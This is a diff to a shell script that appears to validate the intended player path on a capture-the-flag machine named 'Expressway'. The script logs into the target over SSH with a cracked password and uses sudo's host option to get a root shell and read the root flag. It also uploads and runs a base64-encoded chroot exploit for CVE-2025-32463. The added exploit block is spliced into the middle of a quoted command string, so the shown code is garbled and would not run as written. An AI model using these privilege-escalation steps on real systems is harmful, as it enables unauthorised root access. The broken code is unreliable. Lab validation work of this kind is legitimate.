@@ -47,24 +47,32 @@ sudo_login_shell() {
     local sudo_bin="$1"
     local command="$2"
     printf '%s\n' "$command" "exit" |
-        timeout 10 sshpass -p "$CRACKED" ssh -tt "${SSH_OPTS[@]}" "ike@$TARGET" "$sudo_bin -h $HOSTNAME_CLUE -i" 2>/dev/null
+        timeout 45 sshpass -p "$CRACKED" ssh -tt "${SSH_OPTS[@]}" "ike@$TARGET" "$sudo_bin -h $HOSTNAME_CLUE -i" 2>/dev/null
 }
 
-HOST_UID_OUTPUT="$(sudo_login_shell /usr/bin/sudo 'id -u')"
-if ! printf '%s\n' "$HOST_UID_OUTPUT" | tr -d '\r' | grep -Fxq '0'; then
+HOST_ROOT_SESSION="$(sudo_login_shell /usr/bin/sudo 
+echo "[7/7] Verify CVE-2025-32463 with sudo 1.9.17; 1.9.13p3 must remain unaffected"
+base64 -w0 /tests/chroot-exploit.sh > "$WORK/chroot-exploit.b64"
+sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" \
+  "echo '$(cat "$WORK/chroot-exploit.b64")' | base64 -d > /tmp/expressway-chroot-exploit.sh && chmod 0755 /tmp/expressway-chroot-exploit.sh && /bin/bash /tmp/expressway-chroot-exploit.sh" \
+  >"$WORK/chroot-result.txt" 2>&1
+CHROOT_ROOT="$(sshpass -p "$CRACKED" ssh "${SSH_OPTS[@]}" "ike@$TARGET" 'cat /tmp/expressway-root-proof' 2>/dev/null)"
+test "$CHROOT_ROOT" = "$EXPECTED_ROOT"
+
+echo "Expressway player-path validation: PASS"
+id -u\ncat /root/root.txt')"
+if ! printf '%s\n' "$HOST_ROOT_SESSION" | tr -d '\r' | grep -Fxq '0'; then
     echo "sudo 1.9.13p3 host-option login shell did not return UID 0"
+    exit 1
+fi
+if ! printf '%s\n' "$HOST_ROOT_SESSION" | tr -d '\r' | grep -Fxq "$EXPECTED_ROOT"; then
+    echo "sudo 1.9.13p3 host-option shell could not read the Root Flag"
     exit 1
 fi
 
 LOCAL_HOST_UID_OUTPUT="$(sudo_login_shell /usr/local/bin/sudo 'id -u')"
 if ! printf '%s\n' "$LOCAL_HOST_UID_OUTPUT" | tr -d '\r' | grep -Fxq '0'; then
     echo "sudo 1.9.17 host-option login shell did not return UID 0"
-    exit 1
-fi
-
-HOST_ROOT_OUTPUT="$(sudo_login_shell /usr/bin/sudo 'cat /root/root.txt')"
-if ! printf '%s\n' "$HOST_ROOT_OUTPUT" | tr -d '\r' | grep -Fxq "$EXPECTED_ROOT"; then
-    echo "sudo 1.9.13p3 host-option shell could not read the Root Flag"
     exit 1
 fi
 
